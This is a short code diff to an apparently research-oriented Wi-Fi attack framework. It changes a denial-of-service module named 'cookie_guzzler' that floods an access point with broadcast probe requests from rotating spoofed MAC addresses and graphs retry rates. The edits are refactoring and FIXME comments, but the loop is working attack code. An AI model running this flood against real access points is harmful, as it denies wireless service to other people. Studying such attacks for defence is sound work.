@@ -1,4 +1,5 @@
 #include "attacks/DoS_hard/cookie_guzzler/cookie_guzzler.h"
+#include "attacks/mc_mitm/wifi_util.h"
 #include "config/RunStatus.h"
 #include "interrupt.h"
 #include "logger/log.h"
@@ -28,7 +29,7 @@ void run_attack(RunStatus &rs) {
 	for(int i = 0; i < test_count; ++i) {
 		auto ath_mac = firmware::get_rotating_ath_masker_mac(att.get(SK::mac));
 
-		Dot11ProbeRequest probe(HWAddress<6>("ff:ff:ff:ff:ff:ff"), ath_mac);
+		Dot11ProbeRequest probe(tins_mac(MacAddr::broadcast()), tins_mac(ath_mac));
 		probe.addr3(ap.get(SK::mac));
 		probe.ssid("");
 		probe.supported_rates({ 1.0f, 2.0f, 5.5f, 11.0f });
@@ -47,9 +48,9 @@ void run_attack(RunStatus &rs) {
 			log(LogLevel::ERROR, "General Error: {}", e.what());
 		}
 
-		interruptible_sleep(chrono::milliseconds(10));
+		interruptible_sleep(chrono::milliseconds(10));  // FIXME hardcded
 	}
-	interruptible_sleep(chrono::seconds(10));
+	interruptible_sleep(chrono::seconds(10)); // FIXME hardcded
 }
 
 void stats(const RunStatus &rs) { observer::tshark::generate_time_series_retry_graph(rs, "attacker"); }
